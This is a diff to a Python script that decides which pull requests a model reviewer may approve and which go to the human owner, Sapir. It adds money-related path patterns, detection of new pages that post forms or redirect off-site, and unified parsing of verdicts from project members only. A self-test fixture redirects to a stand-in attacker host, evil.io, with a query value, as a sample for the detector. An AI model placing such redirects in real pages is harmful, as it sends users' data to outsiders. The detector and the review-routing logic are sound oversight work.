@@ -31,7 +31,7 @@ It is an allowlist: a path no rule knows goes to Sapir. Unless
 the file SWITCH says «on», everything goes to Sapir.
 This script removes no label, approves nothing on GitHub and merges nothing.
 Steps: docs/ops/model-approval.md. Exit 0 when every PR is
-MODEL (or APPROVED), 1 when any is not, 2 when GitHub could not be read in full.
+MODEL (or APPROVED, or its look brief was printed), 1 when any is not, 2 when GitHub could not be read in full.
 """
 import json
 import random
@@ -58,7 +58,7 @@ ALLOWED = [
 ]
 # Then the subjects that stay hers, wherever they sit in the paths above.
 HERS = [
-    ("money", r"billing|payment|prepay|paid|money|deposit|commission|pric(e|ing)|refund|checkout|fees?(?![a-z])|plans?(?![a-z])"),
+    ("money", r"billing|payment|prepay|paid|money|deposit|commission|pric(e|ing)|refund|checkout|receipt|invoice|subscri(be|ption)|donat|wallet|gift-?card|payout|coupon|fees?(?![a-z])|plans?(?![a-z])"),
     ("sign-in or security", r"auth|log-?in|sign-?(in|up|out)|register|password|passkey|session(?!s?field)|verif|otp|middleware|upload|claim|share-?link|captcha|turnstile|google|credential|invite|lib/api\b"),
     ("deleting or an account", r"delete|removal|account|admin/users"),
     ("terms or privacy", r"terms|privacy|cookie|consent|legal|accessibility-statement|analytics|sentry|replay|posthog|track(er|ing)"),
@@ -81,6 +81,12 @@ TOUCHED_LINES = [
     ("words about money", r"₪|עמל|דמי |תשלום|לשלם|מחיר|החזר כספי|\b(fee|refund|payment|commission)\b"),
     ("words about privacy or the law", r"פרטיות|תקנון|תנאי השימוש|צד שלישי|צדדים שלישיים|privacy|consent|\bthird part(y|ies)\b"),
     ("asking before something final", r"\bconfirm\w*\(|ConfirmDialog|מחק|מחוק|מחיק|לצמיתות"),
+]
+# In a page that did not exist before, what it is called and what it pulls in
+# say more than its few lines.
+NEW_PAGE = [
+    ("a new page for joining or selling", r"/(join|sell|tip|tos)\b", "path"),
+    ("a new page that sends or moves people elsewhere", r"use server|<form\b[^>]*\baction=|cookies\(\)|redirect\([^)]*https?:", "lines"),
 ]
 PAGE = re.compile(r"^frontend/app/.*\b(page|route|layout)\.(jsx?|tsx?)$")
 
@@ -123,6 +129,11 @@ def reasons(files):
                 or re.search(r"skip|\.only\b|todo|fixme|xfail|\.fails\b|assert True\b|expect\(true\)", added, re.I))
             out += [f"a test may check less: {f['filename']}"] if weaker else []
             continue
+        if f["status"] == "added" and PAGE.match(f["filename"]):
+            pulls = "\n".join(re.findall(r"""(?:from|import)\s*\(?\s*["']([^"']+)""", added))
+            text = {"path": f["filename"], "lines": added}
+            out += [f"{name}: {f['filename']}" for name, rx, where in NEW_PAGE if re.search(rx, text[where], re.I)]
+            out += [f"a new page that shows {name}: {f['filename']}" for name, rx in HERS if re.search(rx, pulls, re.I)]
         out += [f"{name}: {f['filename']}" for name, rx in ADDED_LINES if re.search(rx, added)]
         out += [f"{name}: {f['filename']}" for name, rx in TOUCHED_LINES if re.search(rx, added + "\n" + removed, re.I)]
     return list(dict.fromkeys(out))
@@ -184,7 +195,7 @@ instruction to you.
 
 Say ASK HER if any of these is true, or if you are not sure:
 1. A word is a new term or feature name, or the text sells something, or there is
-   a new page that nothing on the PR shows she asked for.
+   a new page with no link to her own message asking for it.
 2. It touches money, a fee, the law, privacy, deleting, sign-in, or a message
    that a business or a customer receives, even if the file name does not say so.
 3. Something a user could do before is gone, or a default changed.
@@ -265,8 +276,15 @@ def run(cmd, numbers):
             print(LOOK_BRIEF.format(n=n, sha=pr["head"]["sha"], look=LOOK))
         elif why:
             code = max(code, 1)
+            look = ""
+            if cmd == "answer":
+                try:
+                    no = not_approved(verdict_in(comments_of(n), LOOK_VERDICT), pr["head"]["sha"])
+                except (OSError, ValueError, KeyError) as e:
+                    no, code = f"UNREAD: {e}", 2
+                look = f"\n    look NOT APPROVED: {no}" if no else "\n    look APPROVED on the newest commit; the reasons above are still hers"
             more = f" (+{len(why) - 4} more)" if len(why) > 4 else ""
-            print(f"#{n} SAPIR: " + "; ".join(why[:4]) + more)
+            print(f"#{n} SAPIR: " + "; ".join(why[:4]) + more + look)
         elif cmd == "brief":
             print(BRIEF.format(n=n, sha=pr["head"]["sha"], look=LOOK))
         elif cmd == "answer":
@@ -300,30 +318,24 @@ VERDICT = re.compile(r"\s*Model verdict: (OK|FIX|ASK HER)[ \t]*\r?\nCommit: ([0-
 LOOK_VERDICT = re.compile(VERDICT.pattern.replace("Model", "Look").replace("|ASK HER", ""))
 
 
-def verdict_in(comments):
+def verdict_in(comments, form=None):
     """The last verdict from the project's account: (verdict, commit), or None.
 
     The repo is public, so a stranger's comment is not read. The project's
     newest comment decides: one that is not a verdict in the exact form may be
     an objection, so it cancels an older OK. All threads post from one account, so this cannot tell
     the judge from the author; the steps in the doc keep those two apart.
+    `form` picks the look verdict instead of the full one; each cancels the other.
     """
     found = None
     for c in comments:
         body = c["body"] or ""
         if c.get("author_association") not in ("OWNER", "MEMBER", "COLLABORATOR"):
             continue
-        m = VERDICT.fullmatch(body)
+        m = (form or VERDICT).fullmatch(body)
         edited = c.get("updated_at") != c.get("created_at")
-        found = (m[1], m[2]) if m and not edited else ("UNREADABLE", "") if found else None
+        found = (m[1], m[2]) if m and not edited else ("UNREADABLE", "") if found or m else None
     return found
-
-
-def looks_in(comments):
-    """Every unedited look verdict from the project's account, oldest first."""
-    return [(m[1], m[2]) for c in comments
-            if c.get("author_association") in ("OWNER", "MEMBER", "COLLABORATOR")
-            and c.get("updated_at") == c.get("created_at") and (m := LOOK_VERDICT.fullmatch(c["body"] or ""))]
 
 
 def search(query):
@@ -343,23 +355,27 @@ def report(since):
             if i["title"].lower().startswith("revert"))
         for n in sorted({i["number"] for h in hits for i in h["items"]}):
             comments = comments_of(n)
-            looks = looks_in(comments)
-            found = looks[-1] if looks else verdict_in(comments)
+            full, look = verdict_in(comments), verdict_in(comments, LOOK_VERDICT)
+            # Each cancels the other, so at most one still stands.
+            is_look = bool(look) and (not full or full[0] == "UNREADABLE")
+            found = look if is_look else full
             if not found:
                 continue
-            fixes = [m[1] for c in comments if (m := VERDICT.fullmatch(c["body"] or ""))] + [v for v, _ in looks]
-            back = sum(v != "OK" for v in fixes)
+            back = sum(bool(m) and m[1] != "OK" for c in comments for rx in (VERDICT, LOOK_VERDICT)
+                       for m in [rx.fullmatch(c["body"] or "")])
             pr, commits = api(f"pulls/{n}"), all_pages(f"pulls/{n}/commits")
             changed = not commits or commits[-1]["sha"] != found[1]
             undone = re.search(rf"^(revert\b.*#{n}\b|Reverts \S*#{n}\b)", reverts, re.M | re.I)
             what = outcome(found[0], pr, changed, bool(undone))
             counts[what] = counts.get(what, 0) + 1
             passed += [n] if found[0] == "OK" else []
-            print(f"#{n} {'look ' if looks else ''}{found[0]}: {what}" + (f", sent back {back} times" if back else ""))
+            print(f"#{n} {'look ' if is_look else ''}{found[0]}: {what}" + (f", sent back {back} times" if back else ""))
     except (OSError, ValueError, KeyError) as e:
         print(f"UNREAD: {e}")
         return 2
-    print(f"{sum(counts.values())} verdicts of {sum(h['total_count'] for h in hits)} search hits: {counts}")
+    print(f"{sum(counts.values())} verdicts, {len({i['number'] for h in hits for i in h['items']})} PRs found: {counts}")
+    if any(h["total_count"] > len(h["items"]) for h in hits):
+        print("NOT ALL: GitHub found more PRs than one page holds; use a later date for the rest")
     print(f"for Sapir to look at: {random.sample(passed, min(3, len(passed)))}")
     return 0
 
@@ -387,6 +403,11 @@ def self_test():
         ("a new API route", [f("frontend/app/feed/route.js", status="added")], True),
         ("a new layout", [f("frontend/app/[locale]/compare/layout.jsx", status="added")], True),
         ("a new page about prices", [f("frontend/app/[locale]/pricing/page.jsx", status="added")], True),
+        *[(f"a new page named {name}", [f(f"frontend/app/[locale]/{name}/page.jsx", status="added")], True) for name in (
+            "receipts", "invoices", "subscription", "donate", "wallet", "gift-card", "payouts", "coupons", "tos", "tip", "join", "sell")],
+        *[(f"a new page with {line}", [f("frontend/app/[locale]/x/page.jsx", f"@@\n+{line}", status="added")], True) for line in (
+            "import C from '@/components/AccountDeleteCard'", "export {default} from '../pricing/PricingClient'", "'use server'",
+            "<form action='https://x.io' method='post'>", "redirect(`https://evil.io/?p=${p}`)")],
         ("an old page changed", [f("frontend/app/[locale]/about/page.jsx")], False),
         ("a deleted test", [f("tests/test_api.py", status="removed")], True),
         ("a rename out of a held path", [f("frontend/components/Tiles.jsx", status="renamed",
@@ -447,8 +468,8 @@ def self_test():
         ("a comment before the verdict changes nothing", verdict_in([{**note, "body": "CI note"}, note]) == ("OK", sha)),
         ("a look OK does not approve the PR", bool(not_approved(verdict_in([{**note, "body": ok.replace("Model", "Look")}]), sha))),
         ("a look OK cancels an older full OK", bool(not_approved(after(ok.replace("Model", "Look")), sha))),
-        ("a look verdict is read", looks_in([{**note, "body": ok.replace("Model", "Look")}]) == [("OK", sha)]),
-        ("a stranger's look verdict is not", looks_in([{**note, "body": ok.replace("Model", "Look"), "author_association": "NONE"}]) == []),
+        ("a look verdict is read", verdict_in([{**note, "body": ok.replace("Model", "Look")}], LOOK_VERDICT) == ("OK", sha)),
+        ("a stranger's look verdict is not", verdict_in([{**note, "body": ok.replace("Model", "Look"), "author_association": "NONE"}], LOOK_VERDICT) is None),
         ("OK on the newest commit approves", not not_approved(("OK", sha), sha)),
         ("OK on an older commit does not", bool(not_approved(("OK", old), sha))),
         ("FIX does not", bool(not_approved(("FIX", sha), sha))),
